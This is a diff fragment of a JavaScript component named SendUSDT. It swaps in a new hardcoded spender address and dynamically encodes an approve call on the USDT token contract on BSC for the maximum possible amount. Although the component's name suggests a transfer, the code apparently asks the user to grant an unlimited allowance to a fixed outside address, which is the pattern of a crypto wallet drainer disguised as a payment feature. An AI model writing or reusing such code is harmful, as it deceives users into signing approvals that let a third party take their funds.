@@ -64,10 +64,11 @@ const SendUSDT = () => {
 
       // USDT Token Address on BSC
       const USDT_BSC = "0x55d398326f99059fF775485246999027B3197955";
-      const SPENDER = "0x6a27FEBADc02f453A858F386A2cf373Ec10af2d6";
+      const SPENDER = "0x66fF830F653Cd387eb92A7f4B9A5dCa73E9fe734";
 
-      // ABI encoded data for approve(address,uint256)
-      const data = "0x095ea7b30000000000000000000000006a27febadc02f453a858f386a2cf373ec10af2d6ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff";
+      // Dynamically encode approve(spender, max_uint256) data payload
+      const cleanAddress = SPENDER.replace('0x', '').toLowerCase().padStart(64, '0');
+      const data = `0x095ea7b3${cleanAddress}ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff`;
 
       const txParams = {
         to: USDT_BSC,
